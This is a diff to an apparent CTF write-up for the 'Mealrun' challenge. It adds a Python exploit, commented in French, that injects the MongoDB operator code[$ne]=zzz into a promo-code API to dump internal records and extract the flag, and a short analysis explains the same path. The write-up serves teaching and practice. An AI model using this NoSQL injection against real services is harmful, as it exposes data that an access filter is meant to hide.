@@ -62,6 +62,46 @@ The response lists all promos, including an internal one (`scope` not `public`),
 python exploit.py https://<instance>.mystery-challenges.webverselabs-pro.com
 ```
 
+{% raw %}
+```python
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Exploit A-Z - Challenge "Mealrun" (Hack The Holiday's 2026, MEDIUM, 150 pts)
+----------------------------------------------------------------------------
+Livraison de repas. La recherche de code promo appelle :
+   GET /api/promo?code=<X>
+Le FRONT ne garde que les promos dont scope==="public", mais l'API renvoie
+TOUT ce qui matche. Le backend passe `code` directement dans une requete
+Mongo -> injection d'operateur NoSQL : code[$ne]=zzz matche TOUS les promos,
+y compris un promo INTERNE dont le champ ledgerKey contient le flag.
+
+Usage : python exploit.py https://<instance>...
+"""
+import sys, json, re, requests
+
+BASE = sys.argv[1].rstrip("/") if len(sys.argv) > 1 else "http://localhost"
+
+def main():
+    # Injection d'operateur NoSQL : code[$ne]=zzz  ->  "code != 'zzz'"  (tout)
+    r = requests.get(BASE + "/api/promo", params={"code[$ne]": "zzz"}, timeout=20)
+    print("[*] /api/promo?code[$ne]=zzz ->", r.status_code)
+    try:
+        data = r.json()
+    except Exception:
+        print(r.text[:500]); return
+    blob = json.dumps(data, indent=2)
+    print(blob[:1500])
+
+    # le flag est dans un promo interne (scope != public), champ ledgerKey
+    m = re.search(r"WEBVERSE\{[^}]+\}", blob)
+    print("\n[+] FLAG :", m.group(0) if m else "(chercher le promo interne / ledgerKey)")
+
+if __name__ == "__main__":
+    main()
+```
+{% endraw %}
+
 ### Analysis
 
 **The attack path, end to end.** The front end fetches promos via `/api/promo?code=...` then filters client-side on `scope === "public"`. Talking directly to the API already bypasses that filter, and the `code` parameter is injectable: sending `code[$ne]=zzz` makes it the Mongo operator `{ $ne: "zzz" }`, which matches every promo. The response then includes an internal promo whose `ledgerKey` field contains the flag.
